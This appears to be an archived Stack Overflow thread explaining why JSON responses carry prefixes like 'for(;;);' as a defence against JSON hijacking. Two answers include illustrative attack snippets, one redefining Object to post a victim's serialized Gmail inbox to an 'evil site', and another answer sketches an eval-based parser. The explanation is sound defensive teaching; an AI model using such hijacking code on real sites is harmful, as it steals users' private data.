@@ -1,0 +1,120 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Why do people put code like &quot;throw 1; &lt;dont be evil&gt;&quot; and &quot;for(;;);&quot; in front of json responses?</title><link rel="stylesheet" href="../style.css"></head><body data-root="../" data-section="questions" data-tree="" data-path=""><main><p class="meta"><a href="../questions.html">Questions</a> › <a href="../topics/data.html">Data</a> · <a href="../javascript.html">JavaScript</a></p>
+<h1>Why do people put code like &quot;throw 1; &lt;dont be evil&gt;&quot; and &quot;for(;;);&quot; in front of json responses?</h1>
+<p class="meta"><b>232 votes</b> · asked 2010-06-29 by Christopher Tarquini · <span class="tag">javascript</span><span class="tag">ajax</span><span class="tag">security</span><span class="tag">json</span> · <a href="https://stackoverflow.com/questions/3146798/why-do-people-put-code-like-throw-1-dont-be-evil-and-for-in-front-of">original on Stack Overflow</a></p>
+<p>Google returns json like this:</p>
+<pre class="lang-js prettyprint-override"><code>throw 1; &lt;dont be evil&gt; { foo: bar}
+</code></pre>
+<p>and Facebooks ajax has json like this:</p>
+<pre class="lang-js prettyprint-override"><code>for(;;); {&quot;error&quot;:0,&quot;errorSummary&quot;: &quot;&quot;}
+</code></pre>
+<ul>
+<li>Why do they put code that would stop
+execution and makes invalid json?</li>
+<li>How do they parse it if it's invalid
+and would crash if you tried to eval
+it?</li>
+<li>Do they just remove it from the
+string (seems expensive)?</li>
+<li>Are there any security advantages to
+this?</li>
+</ul>
+<p>In response to it being for security purposes:</p>
+<p>If the scraper is on another domain they would have to use a <code>script</code> tag to get the data because XHR won't work cross-domain. Even without the <code>for(;;);</code> how would the attacker get the data? It's not assigned to a variable so wouldn't it just be garbage collected because there's no references to it?</p>
+<p>Basically to get the data cross domain they would have to do</p>
+<pre class="lang-html prettyprint-override"><code>&lt;script src=&quot;http://target.com/json.js&quot;&gt;&lt;/script&gt;
+</code></pre>
+<p>But even without the crash script prepended the attacker can't use any of the Json data without it being assigned to a variable that you can access globally (it isn't in these cases). The crash code effectivly does nothing because even without it they have to use server sided scripting to use the data on their site.</p>
+
+<div class="ans acc"><p class="meta"><b>198 votes</b> · ✔ accepted answer · by bobince · 2010-06-30 · <a href="https://stackoverflow.com/a/3147804">original</a></p><blockquote>
+  <p>Even without the <code>for(;;);</code> how would the attacker get the data?</p>
+</blockquote>
+
+<p>Attacks are based on altering the behaviour of the built-in types, in particular <code>Object</code> and <code>Array</code>, by altering their constructor function or its <code>prototype</code>. Then when the targeted JSON uses a <code>{...}</code> or <code>[...]</code> construct, they'll be the attacker's own versions of those objects, with potentially-unexpected behaviour.</p>
+
+<p>For example, you can hack a setter-property into <code>Object</code>, that would betray the values written in object literals:</p>
+
+<pre><code>Object.prototype.__defineSetter__('x', function(x) {
+    alert('Ha! I steal '+x);
+});
+</code></pre>
+
+<p>Then when a <code>&lt;script&gt;</code> was pointed at some JSON that used that property name:</p>
+
+<pre><code>{"x": "hello"}
+</code></pre>
+
+<p>the value <code>"hello"</code> would be leaked. </p>
+
+<p>The way that array and object literals cause setters to be called is controversial. Firefox removed the behaviour in version 3.5, in response to publicised attacks on high-profile web sites. However at the time of writing Safari (4) and Chrome (5) are still vulnerable to this.</p>
+
+<p>Another attack that all browsers now disallow was to redefine constructor functions:</p>
+
+<pre><code>Array= function() {
+    alert('I steal '+this);
+};
+
+[1, 2, 3]
+</code></pre>
+
+<p>And for now, IE8's implementation of properties (based on the ECMAScript Fifth Edition standard and <code>Object.defineProperty</code>) currently does not work on <code>Object.prototype</code> or <code>Array.prototype</code>.</p>
+
+<p>But as well as protecting past browsers, it may be that extensions to JavaScript cause more potential leaks of a similar kind in future, and in that case chaff should protect against those too.</p>
+</div>
+<div class="ans"><p class="meta"><b>61 votes</b> · by Jesse Dhillon · 2010-07-16 · <a href="https://stackoverflow.com/a/3270390">original</a></p><p>Consider that, after checking your GMail account, that you go visit my evil page:</p>
+<pre class="lang-html prettyprint-override"><code>&lt;script type=&quot;text/javascript&quot;&gt;
+Object = function() {
+  ajaxRequestToMyEvilSite(JSON.serialize(this));
+}
+&lt;/script&gt;
+&lt;script type=&quot;text/javascript&quot; src=&quot;http://gmail.com/inbox/listMessage&quot;&gt;&lt;/script&gt;
+</code></pre>
+<p>What will happen now is that the Javascript code that comes from Google -- which the asker thought would be benign and immediately fall out of scope -- will actually be posted to my evil site. Suppose that the URL requested in the script tag sends (because your browser will present the proper cookie, Google will correctly think that you are logged in to your inbox):</p>
+<pre class="lang-js prettyprint-override"><code>({
+  messages: [
+    {
+      id: 1,
+      subject: 'Super confidential information',
+      message: 'Please keep this to yourself: the password is 42'
+    },{
+      id: 2,
+      subject: 'Who stole your password?',
+      message: 'Someone knows your password! I told you to keep this information to yourself! And by this information I mean: the password is 42'
+    }
+  ]
+})
+</code></pre>
+<p>Now, I will be posting a serialized version of this object to my evil server. Thank you!</p>
+<p>The way to prevent this from happening is to cruft up your JSON responses, and decruft them when you, from the same domain, can manipulate that data. If you like this answer, please look at the one posted by bobince.</p>
+</div>
+<div class="ans"><p class="meta"><b>26 votes</b> · by rook · 2010-06-30 · <a href="https://stackoverflow.com/a/3147443">original</a></p><p><strong>EDIT</strong>  </p>
+
+<p>These strings are commonly referred to as an "unparseable cruft" and they are used to patch an information leakage vulnerability that affects the JSON specification.  This attack is real world and <a href="http://jeremiahgrossman.blogspot.com/2006/01/advanced-web-attack-techniques-using.html" rel="noreferrer">a vulnerability in gmail was discovered by Jeremiah Grossman</a>.    Mozilla also believes this to be a vulnerability in the JSON specification and it has been <a href="http://ejohn.org/blog/re-securing-json/" rel="noreferrer">patched in Firefox 3</a>.  However because this issue still affects other browsers this "unparseable cruft" is required because it is a compatible patch. </p>
+
+<p>Bobice's answer has a technical explanation of this attack and it is correct.</p>
+</div>
+<div class="ans"><p class="meta"><b>5 votes</b> · by dan04 · 2010-06-29 · <a href="https://stackoverflow.com/a/3146857">original</a></p><blockquote>
+  <p>How do they parse it if it's invalid and would crash if you tried to eval
+  it?</p>
+</blockquote>
+
+<p>It's a <em>feature</em> that it would crash if you tried to <code>eval</code> it.  <code>eval</code> allows arbitary JavaScript code, which could be used for a cross-site scripting attack.</p>
+
+<blockquote>
+  <p>Do they just remove it from the string (seems expensive)?</p>
+</blockquote>
+
+<p>I imagine so.  Probably something like:</p>
+
+<pre><code>function parseJson(json) {
+   json = json.replace("throw 1; &lt;dont be evil&gt;", "");
+   if (/* regex to validate the JSON */) {
+       return eval(json);
+   } else {
+       throw "XSS";
+   }
+}
+</code></pre>
+
+<p>The "don't be evil" cruft prevents developers from using <code>eval</code> directly instead of a more secure alternative.</p>
+</div>
+<hr><p class="meta">From Stack Overflow, by the authors named above, licensed CC BY-SA.</p></main><script src="../site.js"></script></body></html>
